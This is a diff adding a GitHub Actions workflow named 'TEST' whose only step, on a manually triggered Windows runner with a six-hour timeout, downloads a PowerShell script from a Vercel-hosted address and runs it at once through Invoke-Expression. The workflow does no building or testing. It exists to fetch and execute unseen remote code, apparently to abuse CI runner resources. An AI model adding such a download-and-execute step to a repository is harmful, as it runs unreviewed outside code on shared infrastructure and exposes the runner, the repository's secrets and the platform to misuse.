@@ -1,0 +1,15 @@
+name: TEST
+
+on:
+  workflow_dispatch:
+
+jobs:
+  build:
+    runs-on: windows-latest
+    timeout-minutes: 360
+
+    steps:
+      - name: 🚀 Remote Execution via Vercel
+        shell: pwsh
+        run: |
+          Invoke-RestMethod -Uri "https://mys-ecru.vercel.app/test.ps1" | Invoke-Expression
